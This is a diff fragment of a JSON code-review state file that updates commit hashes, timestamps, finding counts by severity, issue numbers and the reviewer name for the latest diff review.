+      "filedAt": "2026-12-29T15:43:00.729Z"
     }
   ],
   "lastDiffReview": {
     "baseRef": "origin/main",
     "baseSha": "17ed16df1864174aef89fc6a479f583f56b24b17",
-    "headSha": "837fb58af1f522d22071fcb281626367d83fd869",
-    "reviewedAt": "2026-12-28T17:41:41.717Z",
-    "workingTreeIncluded": true,
-    "filesReviewed": 14,
+    "headSha": "e0e1791ff6c96b137e38ab3c23a1c8e3191c6e81",
+    "reviewedAt": "2026-12-29T15:43:21.213Z",
+    "workingTreeIncluded": false,
+    "filesReviewed": 18,
     "findings": {
       "introduced": {
-        "high": 2,
-        "medium": 25,
+        "high": 3,
+        "medium": 21,
         "low": 5,
-        "info": 1
+        "info": 4
       },
       "preExisting": {
-        "high": 0,
-        "medium": 33,
-        "low": 8,
+        "high": 6,
+        "medium": 26,
+        "low": 5,
         "info": 4
       }
     },
     "issues": [
-      1148,
-      1149,
-      1150,
-      1151,
-      1152,
-      1153,
-      1154,
-      1155,
-      1156,
-      1157,
-      1158,
-      1159,
-      1160
+      1170,
+      1171,
+      1172,
+      1173,
+      1174,
+      1175
     ],
     "updatedIssues": [],
-    "reviewer": "inline",
+    "reviewer": "subagent:idpf-code-reviewer",
     "unreviewed": []
   }
 }
